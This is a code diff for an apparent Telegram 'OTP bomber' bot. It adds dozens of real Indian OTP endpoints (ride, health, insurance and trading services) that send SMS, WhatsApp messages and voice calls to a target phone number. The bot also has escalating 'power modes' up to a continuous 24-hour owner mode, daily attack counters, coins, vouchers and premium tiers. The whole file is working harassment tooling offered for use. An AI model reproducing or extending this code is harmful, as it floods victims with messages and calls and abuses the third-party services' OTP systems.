+    {'name': 'Bounce WhatsApp', 'kind': 'wa', 'url': 'https://api.bounceshare.com/v1/auth/send-otp?channel=whatsapp', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobileNumber': phone, 'countryCode': '91', 'channel': 'WHATSAPP'}},
+    {'name': 'Bounce Call', 'kind': 'call', 'url': 'https://api.bounceshare.com/v1/auth/send-otp?channel=voice', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobileNumber': phone, 'countryCode': '91', 'channel': 'VOICE'}},
+    {'name': 'Vogo SMS', 'kind': 'sms', 'url': 'https://api.vogo.in/v1/auth/send-otp?channel=sms', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'SMS'}},
+    {'name': 'Vogo WhatsApp', 'kind': 'wa', 'url': 'https://api.vogo.in/v1/auth/send-otp?channel=whatsapp', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'WHATSAPP'}},
+    {'name': 'Vogo Call', 'kind': 'call', 'url': 'https://api.vogo.in/v1/auth/send-otp?channel=voice', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'VOICE'}},
+    {'name': 'Yulu SMS', 'kind': 'sms', 'url': 'https://api.yulu.bike/v1/auth/send-otp?channel=sms', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'SMS'}},
+    {'name': 'Yulu WhatsApp', 'kind': 'wa', 'url': 'https://api.yulu.bike/v1/auth/send-otp?channel=whatsapp', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'WHATSAPP'}},
+    {'name': 'Yulu Call', 'kind': 'call', 'url': 'https://api.yulu.bike/v1/auth/send-otp?channel=voice', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'VOICE'}},
+    {'name': 'BluSmart SMS', 'kind': 'sms', 'url': 'https://api.blusmart.in/v1/auth/send-otp?channel=sms', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'SMS'}},
+    {'name': 'BluSmart WhatsApp', 'kind': 'wa', 'url': 'https://api.blusmart.in/v1/auth/send-otp?channel=whatsapp', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'WHATSAPP'}},
+    {'name': 'BluSmart Call', 'kind': 'call', 'url': 'https://api.blusmart.in/v1/auth/send-otp?channel=voice', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'VOICE'}},
+    {'name': 'AtherEnergy SMS', 'kind': 'sms', 'url': 'https://api.atherenergy.com/v1/auth/send-otp?channel=sms', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'SMS'}},
+    {'name': 'AtherEnergy WhatsApp', 'kind': 'wa', 'url': 'https://api.atherenergy.com/v1/auth/send-otp?channel=whatsapp', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'WHATSAPP'}},
+    {'name': 'AtherEnergy Call', 'kind': 'call', 'url': 'https://api.atherenergy.com/v1/auth/send-otp?channel=voice', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'VOICE'}},
+    {'name': 'PristynCare SMS', 'kind': 'sms', 'url': 'https://www.pristyncare.com/api/v1/auth/send-otp?channel=sms', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'SMS'}},
+    {'name': 'PristynCare WhatsApp', 'kind': 'wa', 'url': 'https://www.pristyncare.com/api/v1/auth/send-otp?channel=whatsapp', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'WHATSAPP'}},
+    {'name': 'PristynCare Call', 'kind': 'call', 'url': 'https://www.pristyncare.com/api/v1/auth/send-otp?channel=voice', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'VOICE'}},
+    {'name': 'Practo SMS', 'kind': 'sms', 'url': 'https://www.practo.com/api/v1/accounts/send-otp?channel=sms', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'phoneNumber': phone, 'countryCode': '91', 'channel': 'SMS'}},
+    {'name': 'Practo WhatsApp', 'kind': 'wa', 'url': 'https://www.practo.com/api/v1/accounts/send-otp?channel=whatsapp', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'phoneNumber': phone, 'countryCode': '91', 'channel': 'WHATSAPP'}},
+    {'name': 'Practo Call', 'kind': 'call', 'url': 'https://www.practo.com/api/v1/accounts/send-otp?channel=voice', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'phoneNumber': phone, 'countryCode': '91', 'channel': 'VOICE'}},
+    {'name': 'Netmeds SMS', 'kind': 'sms', 'url': 'https://www.netmeds.com/api/v1/customer/send-otp?channel=sms', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'SMS'}},
+    {'name': 'Netmeds WhatsApp', 'kind': 'wa', 'url': 'https://www.netmeds.com/api/v1/customer/send-otp?channel=whatsapp', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'WHATSAPP'}},
+    {'name': 'Netmeds Call', 'kind': 'call', 'url': 'https://www.netmeds.com/api/v1/customer/send-otp?channel=voice', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'VOICE'}},
+    {'name': 'MFine SMS', 'kind': 'sms', 'url': 'https://api.mfine.co/v1/auth/send-otp?channel=sms', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'SMS'}},
+    {'name': 'MFine WhatsApp', 'kind': 'wa', 'url': 'https://api.mfine.co/v1/auth/send-otp?channel=whatsapp', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'WHATSAPP'}},
+    {'name': 'MFine Call', 'kind': 'call', 'url': 'https://api.mfine.co/v1/auth/send-otp?channel=voice', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'VOICE'}},
+    {'name': 'HealthifyMe SMS', 'kind': 'sms', 'url': 'https://api.healthifyme.com/v1/auth/send-otp?channel=sms', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'SMS'}},
+    {'name': 'HealthifyMe WhatsApp', 'kind': 'wa', 'url': 'https://api.healthifyme.com/v1/auth/send-otp?channel=whatsapp', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'WHATSAPP'}},
+    {'name': 'HealthifyMe Call', 'kind': 'call', 'url': 'https://api.healthifyme.com/v1/auth/send-otp?channel=voice', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'VOICE'}},
+    {'name': 'CultFit SMS', 'kind': 'sms', 'url': 'https://www.cult.fit/api/v1/auth/send-otp?channel=sms', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'SMS'}},
+    {'name': 'CultFit WhatsApp', 'kind': 'wa', 'url': 'https://www.cult.fit/api/v1/auth/send-otp?channel=whatsapp', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'WHATSAPP'}},
+    {'name': 'CultFit Call', 'kind': 'call', 'url': 'https://www.cult.fit/api/v1/auth/send-otp?channel=voice', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'VOICE'}},
+    {'name': 'FITTR SMS', 'kind': 'sms', 'url': 'https://api.fittr.com/v1/auth/send-otp?channel=sms', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'SMS'}},
+    {'name': 'FITTR WhatsApp', 'kind': 'wa', 'url': 'https://api.fittr.com/v1/auth/send-otp?channel=whatsapp', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'WHATSAPP'}},
+    {'name': 'FITTR Call', 'kind': 'call', 'url': 'https://api.fittr.com/v1/auth/send-otp?channel=voice', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'VOICE'}},
+    {'name': 'Portea SMS', 'kind': 'sms', 'url': 'https://www.portea.com/api/v1/auth/send-otp?channel=sms', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'SMS'}},
+    {'name': 'Portea WhatsApp', 'kind': 'wa', 'url': 'https://www.portea.com/api/v1/auth/send-otp?channel=whatsapp', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'WHATSAPP'}},
+    {'name': 'Portea Call', 'kind': 'call', 'url': 'https://www.portea.com/api/v1/auth/send-otp?channel=voice', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'VOICE'}},
+    {'name': 'Thyrocare SMS', 'kind': 'sms', 'url': 'https://www.thyrocare.com/api/v1/auth/send-otp?channel=sms', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'SMS'}},
+    {'name': 'Thyrocare WhatsApp', 'kind': 'wa', 'url': 'https://www.thyrocare.com/api/v1/auth/send-otp?channel=whatsapp', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'WHATSAPP'}},
+    {'name': 'Thyrocare Call', 'kind': 'call', 'url': 'https://www.thyrocare.com/api/v1/auth/send-otp?channel=voice', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'VOICE'}},
+    {'name': 'DrLalPathLabs SMS', 'kind': 'sms', 'url': 'https://www.lalpathlabs.com/api/v1/auth/send-otp?channel=sms', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'SMS'}},
+    {'name': 'DrLalPathLabs WhatsApp', 'kind': 'wa', 'url': 'https://www.lalpathlabs.com/api/v1/auth/send-otp?channel=whatsapp', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'WHATSAPP'}},
+    {'name': 'DrLalPathLabs Call', 'kind': 'call', 'url': 'https://www.lalpathlabs.com/api/v1/auth/send-otp?channel=voice', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'VOICE'}},
+    {'name': 'PolicyBazaar SMS', 'kind': 'sms', 'url': 'https://www.policybazaar.com/api/v1/auth/send-otp?channel=sms', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'SMS'}},
+    {'name': 'PolicyBazaar WhatsApp', 'kind': 'wa', 'url': 'https://www.policybazaar.com/api/v1/auth/send-otp?channel=whatsapp', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'WHATSAPP'}},
+    {'name': 'PolicyBazaar Call', 'kind': 'call', 'url': 'https://www.policybazaar.com/api/v1/auth/send-otp?channel=voice', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'VOICE'}},
+    {'name': 'Acko SMS', 'kind': 'sms', 'url': 'https://www.acko.com/api/v1/auth/send-otp?channel=sms', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'SMS'}},
+    {'name': 'Acko WhatsApp', 'kind': 'wa', 'url': 'https://www.acko.com/api/v1/auth/send-otp?channel=whatsapp', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'WHATSAPP'}},
+    {'name': 'Acko Call', 'kind': 'call', 'url': 'https://www.acko.com/api/v1/auth/send-otp?channel=voice', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'VOICE'}},
+    {'name': 'GoDigit SMS', 'kind': 'sms', 'url': 'https://www.godigit.com/api/v1/auth/send-otp?channel=sms', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'SMS'}},
+    {'name': 'GoDigit WhatsApp', 'kind': 'wa', 'url': 'https://www.godigit.com/api/v1/auth/send-otp?channel=whatsapp', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'WHATSAPP'}},
+    {'name': 'GoDigit Call', 'kind': 'call', 'url': 'https://www.godigit.com/api/v1/auth/send-otp?channel=voice', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'VOICE'}},
+    {'name': 'Coverfox SMS', 'kind': 'sms', 'url': 'https://www.coverfox.com/api/v1/auth/send-otp?channel=sms', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'SMS'}},
+    {'name': 'Coverfox WhatsApp', 'kind': 'wa', 'url': 'https://www.coverfox.com/api/v1/auth/send-otp?channel=whatsapp', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'WHATSAPP'}},
+    {'name': 'Coverfox Call', 'kind': 'call', 'url': 'https://www.coverfox.com/api/v1/auth/send-otp?channel=voice', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'VOICE'}},
+    {'name': 'Turtlemint SMS', 'kind': 'sms', 'url': 'https://www.turtlemint.com/api/v1/auth/send-otp?channel=sms', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'SMS'}},
+    {'name': 'Turtlemint WhatsApp', 'kind': 'wa', 'url': 'https://www.turtlemint.com/api/v1/auth/send-otp?channel=whatsapp', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'WHATSAPP'}},
+    {'name': 'Turtlemint Call', 'kind': 'call', 'url': 'https://www.turtlemint.com/api/v1/auth/send-otp?channel=voice', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'VOICE'}},
+    {'name': 'Groww SMS', 'kind': 'sms', 'url': 'https://groww.in/v1/api/auth/send-otp?channel=sms', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'SMS'}},
+    {'name': 'Groww WhatsApp', 'kind': 'wa', 'url': 'https://groww.in/v1/api/auth/send-otp?channel=whatsapp', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'WHATSAPP'}},
+    {'name': 'Groww Call', 'kind': 'call', 'url': 'https://groww.in/v1/api/auth/send-otp?channel=voice', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'VOICE'}},
+    {'name': 'Upstox SMS', 'kind': 'sms', 'url': 'https://api.upstox.com/v2/auth/send-otp?channel=sms', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'SMS'}},
+    {'name': 'Upstox WhatsApp', 'kind': 'wa', 'url': 'https://api.upstox.com/v2/auth/send-otp?channel=whatsapp', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'WHATSAPP'}},
+    {'name': 'Upstox Call', 'kind': 'call', 'url': 'https://api.upstox.com/v2/auth/send-otp?channel=voice', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'VOICE'}},
+    {'name': 'Dhan SMS', 'kind': 'sms', 'url': 'https://api.dhan.co/v2/auth/send-otp?channel=sms', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'SMS'}},
+    {'name': 'Dhan WhatsApp', 'kind': 'wa', 'url': 'https://api.dhan.co/v2/auth/send-otp?channel=whatsapp', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'WHATSAPP'}},
+    {'name': 'Dhan Call', 'kind': 'call', 'url': 'https://api.dhan.co/v2/auth/send-otp?channel=voice', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {'mobile': phone, 'countryCode': '91', 'channel': 'VOICE'}}
+]
 
 # ==========================================
 # ⚡ POWER MODES
 # ==========================================
 POWER_MODES = {
-    "100": {"label": "⚡ 100% Standard", "mult": 1, "no_sleep": False, "vip_only": False, "owner_only": False},
-    "200": {"label": "⚡⚡ 200% Boosted", "mult": 2, "no_sleep": False, "vip_only": True, "owner_only": False},
-    "300": {"label": "⚡⚡⚡ 300% Overdrive", "mult": 3, "no_sleep": False, "vip_only": True, "owner_only": False},
-    "max": {"label": "🔥 OWNER MAX (Non-Stop)", "mult": 3, "no_sleep": True, "vip_only": True, "owner_only": True},
+    "100": {
+        "label": "⚡ 100% Standard",
+        "mult": 1,
+        "no_sleep": False,
+        "vip_only": False,
+        "owner_only": False,
+    },
+    "200": {
+        "label": "⚡⚡ 200% Boosted",
+        "mult": 2,
+        "no_sleep": False,
+        "vip_only": True,
+        "owner_only": False,
+    },
+    "300": {
+        "label": "⚡⚡⚡ 300% Overdrive",
+        "mult": 3,
+        "no_sleep": False,
+        "vip_only": True,
+        "owner_only": False,
+    },
+    "max": {
+        "label": "🔥 OWNER MAX (Continuous 24h)",
+        "mult": 3,
+        "no_sleep": True,
+        "vip_only": True,
+        "owner_only": True,
+    },
 }
 
 
@@ -95,35 +1527,31 @@ def generate_voucher_code() -> str:
     return "".join(random.choices("ABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789", k=10))
 
 
-def extract_phone(text: str):
-    """Extract a valid 10-digit Indian mobile number from text."""
-    digits = re.sub(r"\D", "", str(text or ""))
-    if digits.startswith("91") and len(digits) == 12:
-        digits = digits[2:]
-    if digits.startswith("0") and len(digits) == 11:
-        digits = digits[1:]
-    if len(digits) == 10 and digits[0] in "6789":
-        return digits
-    return None
-
-
 # ==========================================
-# 💾 DATABASE MANAGER (main DB — users, settings, etc.)
+# 💾 DATABASE MANAGER
 # ==========================================
 class Database:
     def __init__(self, db_path: str = DB_NAME):
         self.db_path = db_path
         self.conn = sqlite3.connect(db_path, check_same_thread=False)
         self.conn.row_factory = sqlite3.Row
+        # WAL mode for better concurrency
+        try:
+            self.conn.execute("PRAGMA journal_mode=WAL")
+            self.conn.execute("PRAGMA synchronous=NORMAL")
+        except Exception:
+            pass
         self.create_tables()
 
     def _commit_and_sync(self, reason: str, immediate: bool = False):
         self.conn.commit()
         sync_prefixes = (
-            "grant_premium:", "revoke_premium:", "ban_status:", "protect_number:",
-            "unprotect_number:", "add_channel:", "remove_channel:", "voucher_create:",
-            "voucher_delete:", "voucher_redeem:", "coin_add:", "coin_deduct:",
-            "daily_gift:", "setting:", "user_powers:",
+            "grant_premium:", "revoke_premium:", "ban_status:",
+            "protect_number:", "unprotect_number:",
+            "add_channel:", "remove_channel:",
+            "voucher_create:", "voucher_delete:", "voucher_redeem:",
+            "coin_add:", "coin_deduct:", "daily_gift:",
+            "setting:", "maintenance:", "power_toggle:",
         )
         if reason.startswith(sync_prefixes):
             try:
@@ -132,9 +1560,8 @@ class Database:
                 pass
 
     def create_tables(self):
-        c = self.conn.cursor()
-
-        c.execute("""
+        cursor = self.conn.cursor()
+        cursor.execute("""
             CREATE TABLE IF NOT EXISTS users (
                 user_id INTEGER PRIMARY KEY,
                 username TEXT,
@@ -148,11 +1575,10 @@ class Database:
                 daily_attack_date TEXT,
                 coins INTEGER DEFAULT 0,
                 last_daily_gift TEXT,
-                allowed_powers TEXT,
                 created_at DATETIME DEFAULT CURRENT_TIMESTAMP
             )
         """)
-        c.execute("""
+        cursor.execute("""
             CREATE TABLE IF NOT EXISTS protected_numbers (
                 phone TEXT PRIMARY KEY,
                 added_by INTEGER,
@@ -160,7 +1586,7 @@ class Database:
                 created_at DATETIME DEFAULT CURRENT_TIMESTAMP
             )
         """)
-        c.execute("""
+        cursor.execute("""
             CREATE TABLE IF NOT EXISTS force_channels (
                 id INTEGER PRIMARY KEY AUTOINCREMENT,
                 chat_id TEXT UNIQUE NOT NULL,
@@ -169,7 +1595,7 @@ class Database:
                 created_at DATETIME DEFAULT CURRENT_TIMESTAMP
             )
         """)
-        c.execute("""
+        cursor.execute("""
             CREATE TABLE IF NOT EXISTS activity_logs (
                 id INTEGER PRIMARY KEY AUTOINCREMENT,
                 user_id INTEGER,
@@ -178,7 +1604,7 @@ class Database:
                 created_at DATETIME DEFAULT CURRENT_TIMESTAMP
             )
         """)
-        c.execute("""
+        cursor.execute("""
             CREATE TABLE IF NOT EXISTS vouchers (
                 code TEXT PRIMARY KEY,
                 coins INTEGER NOT NULL,
@@ -188,7 +1614,7 @@ class Database:
                 created_at DATETIME DEFAULT CURRENT_TIMESTAMP
             )
         """)
-        c.execute("""
+        cursor.execute("""
             CREATE TABLE IF NOT EXISTS voucher_redemptions (
                 voucher_code TEXT NOT NULL,
                 user_id INTEGER NOT NULL,
@@ -196,33 +1622,31 @@ class Database:
                 PRIMARY KEY (voucher_code, user_id)
             )
         """)
-        c.execute("""
+        cursor.execute("""
             CREATE TABLE IF NOT EXISTS settings (
                 key TEXT PRIMARY KEY,
                 value TEXT
             )
         """)
-        c.execute("""
-            CREATE TABLE IF NOT EXISTS api_pool (
-                id INTEGER PRIMARY KEY AUTOINCREMENT,
-                name TEXT,
-                url TEXT NOT NULL,
-                method TEXT DEFAULT 'GET',
-                headers TEXT,
-                body TEXT,
-                enabled INTEGER DEFAULT 1,
-                last_status TEXT,
-                last_latency INTEGER,
-                created_at DATETIME DEFAULT CURRENT_TIMESTAMP
+        cursor.execute("""
+            CREATE TABLE IF NOT EXISTS api_status (
+                name TEXT PRIMARY KEY,
+                url TEXT,
+                working INTEGER DEFAULT 0,
+                status_code INTEGER,
+                error TEXT,
+                latency_ms INTEGER,
+                checked_at DATETIME DEFAULT CURRENT_TIMESTAMP
             )
         """)
         self._ensure_columns()
+        self._seed_settings()
         self.conn.commit()
 
     def _ensure_columns(self):
-        c = self.conn.cursor()
-        c.execute("PRAGMA table_info(users)")
-        existing = {row["name"] for row in c.fetchall()}
+        cursor = self.conn.cursor()
+        cursor.execute("PRAGMA table_info(users)")
+        existing = {row["name"] for row in cursor.fetchall()}
         migrations = {
             "first_name": "TEXT",
             "is_banned": "INTEGER DEFAULT 0",
@@ -232,70 +1656,87 @@ class Database:
             "daily_attack_date": "TEXT",
             "coins": "INTEGER DEFAULT 0",
             "last_daily_gift": "TEXT",
-            "allowed_powers": "TEXT",
         }
         for col, col_type in migrations.items():
             if col not in existing:
-                c.execute(f"ALTER TABLE users ADD COLUMN {col} {col_type}")
+                cursor.execute(f"ALTER TABLE users ADD COLUMN {col} {col_type}")
 
-    # ---- Settings -----------------------------------------------------
-    def get_setting(self, key: str, default=None):
-        c = self.conn.cursor()
-        c.execute("SELECT value FROM settings WHERE key = ?", (key,))
-        row = c.fetchone()
+    def _seed_settings(self):
+        cursor = self.conn.cursor()
+        for k, v in DEFAULT_SETTINGS.items():
+            cursor.execute("INSERT OR IGNORE INTO settings (key, value) VALUES (?, ?)", (k, v))
+
+    # ============ SETTINGS ============
+    def get_setting(self, key: str, default: str = "") -> str:
+        cursor = self.conn.cursor()
+        cursor.execute("SELECT value FROM settings WHERE key = ?", (key,))
+        row = cursor.fetchone()
         return row["value"] if row else default
 
     def set_setting(self, key: str, value: str):
-        c = self.conn.cursor()
-        c.execute("INSERT OR REPLACE INTO settings (key, value) VALUES (?, ?)", (key, str(value)))
-        self._commit_and_sync(f"setting:{key}", immediate=True)
+        cursor = self.conn.cursor()
+        cursor.execute("INSERT OR REPLACE INTO settings (key, value) VALUES (?, ?)", (key, str(value)))
+        self._commit_and_sync(f"setting:{key}={value}", immediate=True)
 
-    # ---- Activity Logs ------------------------------------------------
-    def log_activity(self, user_id, action: str, details: str = "", immediate_sync: bool = False):
-        c = self.conn.cursor()
-        c.execute(
+    def is_maintenance(self) -> bool:
+        return self.get_setting("maintenance_mode", "0") == "1"
+
+    def set_maintenance(self, on: bool):
+        self.set_setting("maintenance_mode", "1" if on else "0")
+
+    # ============ LOGS ============
+    def log_activity(self, user_id, action, details="", immediate_sync=False):
+        cursor = self.conn.cursor()
+        cursor.execute(
             "INSERT INTO activity_logs (user_id, action, details) VALUES (?, ?, ?)",
             (user_id, action, details),
         )
         self.conn.commit()
+        if immediate_sync:
+            try:
+                hosting.mark_admin_change(f"log:{action}")
+            except Exception:
+                pass
 
-    def get_recent_logs(self, limit: int = 20):
-        c = self.conn.cursor()
-        c.execute("SELECT * FROM activity_logs ORDER BY id DESC LIMIT ?", (limit,))
-        return c.fetchall()
+    def get_recent_logs(self, limit=20):
+        cursor = self.conn.cursor()
+        cursor.execute("SELECT * FROM activity_logs ORDER BY id DESC LIMIT ?", (limit,))
+        return cursor.fetchall()
 
-    # ---- Users --------------------------------------------------------
+    # ============ USERS ============
     def add_user(self, user_id, username, first_name="", referrer_id=None):
-        c = self.conn.cursor()
-        c.execute("SELECT user_id, referred_by FROM users WHERE user_id = ?", (user_id,))
-        existing = c.fetchone()
+        cursor = self.conn.cursor()
+        cursor.execute("SELECT user_id FROM users WHERE user_id = ?", (user_id,))
+        existing = cursor.fetchone()
         today_str = datetime.now().strftime("%Y-%m-%d")
-
         if existing is None:
             valid_referrer = None
             if referrer_id and referrer_id != user_id:
-                c.execute("SELECT user_id FROM users WHERE user_id = ?", (referrer_id,))
-                if c.fetchone():
+                cursor.execute("SELECT user_id FROM users WHERE user_id = ?", (referrer_id,))
+                if cursor.fetchone():
                     valid_referrer = referrer_id
-            c.execute(
-                "INSERT INTO users (user_id, username, first_name, referred_by, daily_attacks, daily_attack_date, coins) "
-                "VALUES (?, ?, ?, ?, 0, ?, 0)",
+            cursor.execute(
+                """INSERT INTO users (user_id, username, first_name, referred_by,
+                   daily_attacks, daily_attack_date, coins)
+                   VALUES (?, ?, ?, ?, 0, ?, 0)""",
                 (user_id, username, first_name or "", valid_referrer, today_str),
             )
-            self._commit_and_sync(f"new_user:{user_id}", immediate=False)
+            self._commit_and_sync(f"new_user:{user_id}")
             self.log_activity(user_id, "NEW_USER", f"@{username or 'none'} ({first_name or ''})")
             if valid_referrer:
                 return self._process_referral(valid_referrer, user_id)
         else:
-            c.execute("UPDATE users SET username = ?, first_name = ? WHERE user_id = ?",
-                      (username, first_name or "", user_id))
+            cursor.execute(
+                "UPDATE users SET username = ?, first_name = ? WHERE user_id = ?",
+                (username, first_name or "", user_id),
+            )
             self.conn.commit()
         return None
 
     def _process_referral(self, referrer_id, referred_user_id):
-        c = self.conn.cursor()
-        c.execute("SELECT premium_expiry, referral_count FROM users WHERE user_id = ?", (referrer_id,))
-        row = c.fetchone()
+        cursor = self.conn.cursor()
+        cursor.execute("SELECT premium_expiry, referral_count FROM users WHERE user_id = ?", (referrer_id,))
+        row = cursor.fetchone()
         if not row:
             return None
         now = datetime.now()
@@ -303,62 +1744,58 @@ class Database:
         base_time = current_expiry if (current_expiry and current_expiry > now) else now
         new_expiry = base_time + timedelta(hours=REFERRAL_REWARD_HOURS)
         new_ref_count = (row["referral_count"] or 0) + 1
-        c.execute("UPDATE users SET premium_expiry = ?, referral_count = ? WHERE user_id = ?",
-                  (new_expiry.isoformat(), new_ref_count, referrer_id))
+        cursor.execute(
